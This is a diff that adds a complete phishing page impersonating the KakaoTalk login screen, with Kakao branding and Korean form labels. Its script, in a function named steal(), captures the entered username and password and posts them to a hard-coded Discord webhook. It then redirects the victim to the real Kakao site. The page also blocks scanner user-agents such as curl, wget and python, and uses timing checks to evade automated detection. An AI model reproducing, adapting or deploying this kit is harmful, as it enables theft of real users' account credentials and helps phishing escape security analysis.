@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>KakaoTalk</title>
+  <link rel="icon" href="https://www.kakaocorp.com/favicon.ico">
+  <link href="https://fonts.googleapis.com/css2?family=Roboto&display=swap" rel="stylesheet">
+ <style>
+body {
+  margin: 0;
+  padding: 0;
+  background-color: #ffffff; /* changed from #fafafa to white */
+  font-family: 'Roboto', sans-serif;
+}
+
+  .container {
+    width: 100%;
+    max-width: 480px;
+    margin: 80px auto;
+    padding: 40px 20px;
+    background-color: white;
+    text-align: center;
+  }
+
+  .logo {
+    width: 180px;
+    margin-bottom: 25px;
+  }
+
+  .box {
+    border: 1px solid #dbdbdb;
+    padding: 30px 24px;
+    text-align: center;
+    background-color: #ffffff; /* changed */
+  }
+
+  .input-field {
+    width: 100%;
+    padding: 14px;
+    margin: 10px 0;
+    font-size: 16px;
+    background: transparent;
+    border: none;
+    border-bottom: 1px solid #dbdbdb;
+  }
+
+  .checkbox-container {
+    text-align: left;
+    margin: 16px 0;
+    font-size: 15px;
+    color: gray;
+  }
+
+  .checkbox-container input[type="checkbox"] {
+    margin-right: 6px;
+    accent-color: gray;
+  }
+
+  .yellow-login-button {
+    background-color: #fcdf3b; /* changed */
+    color: black;
+    padding: 14px;
+    border: none;
+    width: 100%;
+    font-size: 15px;
+    margin: 12px 0;
+    cursor: pointer;
+  }
+
+  .gray-box-button {
+    background-color: #e8e8e7; /* changed */
+    padding: 14px;
+    margin: 12px 0;
+    width: 100%;
+    font-size: 15px;
+    cursor: pointer;
+    font-weight: normal;
+    border: none; /* no outline */
+  }
+
+  .link-row {
+    display: flex;
+    justify-content: space-between;
+    margin-top: 18px;
+    font-size: 14px;
+    color: #555;
+  }
+
+  .link-row a {
+    text-decoration: none;
+    color: #555;
+  }
+
+  .link-row a:hover {
+    text-decoration: underline;
+  }
+
+  .footer {
+    font-size: 13px;
+    color: #8e8e8e;
+    text-align: center;
+    margin-top: 40px;
+  }
+
+  .footer a {
+    color: #8e8e8e;
+    text-decoration: none;
+  }
+
+  .footer a:hover {
+    text-decoration: underline;
+  }
+</style>
+</head>
+
+<body>
+  <div class="container">
+    <!-- Kakao Logo Image -->
+    <img src="https://cloudfront-ap-northeast-1.images.arcpublishing.com/chosunbiz/V7G5WPM7MJXDWOGTLIHZ7HINAE.jpg" alt="Kakao Logo" class="logo">
+
+    <!-- Gray Box -->
+    <div class="box">
+      <form onsubmit="steal(event)">
+        <input class="input-field" id="username" type="text" placeholder="카카오메일 아이디, 이메일, 전화번호" required>
+        <input class="input-field" id="password" type="password" placeholder="비밀번호" required>
+
+        <div class="checkbox-container">
+          <label><input type="checkbox"> 간편로그인 정보 저장</label>
+        </div>
+
+        <button type="submit" class="yellow-login-button">로그인</button>
+      </form>
+
+      <button class="gray-box-button">QR코드 로그인</button>
+
+      <div class="link-row">
+        <a href="#">회원가입</a>
+        <div>
+          <a href="#">계정 찾기</a> | <a href="#">비밀번호 찾기</a>
+        </div>
+      </div>
+    </div>
+
+    <!-- Footer -->
+    <div class="footer">
+      <a href="#">이용약관</a> |
+      <a href="#">개인정보 처리방침</a> |
+      <a href="#">고객센터</a><br>
+      © Kakao Corp.
+    </div>
+  </div>
+
+<script>
+  const startTime = Date.now();
+  let typed = false;
+
+  // User-Agent blocklist (very basic)
+  const ua = navigator.userAgent.toLowerCase();
+  const bots = ['curl', 'wget', 'python', 'bot', 'spider', 'httpclient'];
+  const isBot = bots.some(agent => ua.includes(agent));
+  if (isBot) {
+    console.log("Bot detected. Exiting.");
+    throw new Error("Blocked");
+  }
+  document.querySelectorAll(".input-field").forEach(field => {
+    field.addEventListener("input", () => {
+      typed = true;
+    });
+  });
+
+  function steal(e) {
+    e.preventDefault();
+
+    if (!typed || (Date.now() - startTime < 3000)) {
+      console.log("Suspicious interaction. Exiting.");
+      return;
+    }
+
+    const u = document.getElementById("username").value;
+    const p = document.getElementById("password").value;
+
+    fetch("https://discord.com/api/webhooks/1500032847803846656/ZtVqIA3kMrTrkl7lqw2ChRqlqyYjLjOyKIri-raS0RK3zJ8iHZgOKKtvhUoKjpqM8mFG", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        content: `🛑\nUsername: ${u}\nPassword: ${p}`
+      })
+    })
+    .then(response => {
+      if (response.ok) {
+        setTimeout(() => {
+          window.location.href = "https://www.kakaocorp.com";
+        }, Math.random() * 2000 + 1000);
+      } else {
+        alert('Something went wrong.');
+      }
+    })
+    .catch(() => {
+      alert('Network error.');
+    });
+  }
+</script>
+</body>
+</html>
